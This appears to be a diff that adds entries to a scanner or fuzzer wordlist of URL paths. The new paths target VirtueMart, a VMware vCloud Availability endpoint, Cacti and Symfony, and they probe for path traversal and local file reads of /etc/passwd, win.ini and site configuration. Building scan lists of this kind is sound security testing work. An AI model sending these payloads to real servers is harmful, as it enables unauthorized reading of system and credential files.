@@ -750,3 +750,12 @@
 /bin/skin/..%252f/..%252f..%252f..%252f..%252f..%252f..%252f..%252fetc/passwd
 /signalk/v2/api/resources/routes/..%2F..%2F..%2F..%2Fpackage.json
 /%5B:local:/etc%5D/passwd
+/modules/mod_virtuemart_cart/mod_virtuemart_cart.xml
+/index.php?option=com_virtuemart&view=../../../nonexistent&tmpl=component
+/index.php?option=com_virtuemart&view=../../../configuration&tmpl=component
+/ui/vcav-bootstrap/rest/vcav-providers/provider-logo?url=file%3a///etc/passwd
+/ui/vcav-bootstrap/rest/vcav-providers/provider-logo?url=file%3a///c%3a/windows/win.ini
+/vsphere-client/vcav-bootstrap/rest/vcav-providers/provider-logo?url=file%3a///etc/passwd
+/vsphere-client/vcav-bootstrap/rest/vcav-providers/provider-logo?url=file%3a///c%3a/windows/win.ini
+/graph_image.php?local_graph_id=1&rra_id=0&show_source=1&graph_theme=midwinter/.
+/assets/images/%2e%2e/%2e%2e/vendor/symfony/error-handler/Resources/assets/images/symfony-logo.svg
